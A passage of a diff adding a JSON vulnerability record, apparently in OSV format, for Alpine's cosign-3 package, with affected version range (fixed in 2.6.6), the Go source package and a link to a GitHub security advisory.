+        "purl": "pkg:apk/alpine/cosign-3?os_name=alpine\u0026os_version=3.23"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.6.6"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "go",
+        "source_package": "github.com/sigstore/cosign/v2"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/sigstore/cosign/security/advisories/GHSA-m887-h3mp-ww97"
+    }
+  ]
+}
